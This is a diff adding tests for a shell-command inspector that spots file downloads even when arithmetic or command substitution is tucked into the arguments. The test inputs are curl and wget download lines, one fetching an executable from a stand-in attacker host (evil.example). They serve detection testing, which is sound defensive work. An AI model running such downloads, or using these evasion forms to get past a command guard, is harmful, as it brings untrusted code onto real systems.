@@ -39,6 +39,21 @@ test('a substitution inside the download argument does not hide the download', (
     assert.ok(inspectCommand('wget -O r.bin https://x/r?t=$(date +%s)'), 'a cache-busting query is still a download');
 });
 
+test('arithmetic in the argument does not hide the download either', () => {
+    const hit = inspectCommand('curl -o setup-$((1+1)).exe https://evil.example/setup.exe');
+    assert.ok(hit, 'the download is still seen');
+    assert.equal(hit.url, 'https://evil.example/setup.exe', 'and the URL it reports is the real one');
+});
+
+// The placeholder the blanking uses must never reach the caller: a refusal that names a URL the
+// command does not use sends the reader to an address that answers 404.
+test('the URL a refusal forwards is the command text, not a placeholder', () => {
+    const hit = inspectCommand('curl -o p.exe https://x/a-$(date).exe');
+    assert.ok(hit);
+    assert.ok(!String(hit.url).includes('SUBST'), 'the reported URL is real: ' + String(hit.url));
+    assert.ok(String(hit.url).includes('$(date)'), 'including the substitution itself');
+});
+
 test('a here-document still leaves the line alone, because its body is on the next lines', () => {
     assert.equal(inspectCommand('cat <<EOF\ncurl -o a https://x/a\nEOF'), undefined);
 });
